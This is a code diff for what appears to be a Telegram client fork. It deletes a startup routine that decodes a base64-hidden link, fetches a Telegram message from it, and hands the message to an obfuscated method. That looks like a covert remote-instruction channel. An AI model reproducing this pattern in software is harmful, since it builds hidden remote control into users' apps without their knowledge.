@@ -252,26 +252,6 @@ object CherrygramCoreConfig: CoroutineScope by CoroutineScope(
         }
 
         migratePreferences()
-
-        loadMessages()
-    }
-
-    private fun loadMessages() {
-        val account = UserConfig.selectedAccount
-        if (!UserConfig.getInstance(account).isClientActivated) return
-
-        MessageLoader.loadMessageByLink(account, DonatesManager.decodeBase64Array(Extra.TG_BLOCKED_URL), object : MessageLoader.Callback {
-            override fun onLoaded(message: MessageObject?) {
-                if (message == null) return
-                launch(Dispatchers.IO) {
-                    AutoBackupUserAgent.woifwfwif4343(message)
-                }
-            }
-
-            override fun onError(error: String?) {
-                CherrygramLogger.e({ "MessageLoader: $error" }, true)
-            }
-        })
     }
 
 }
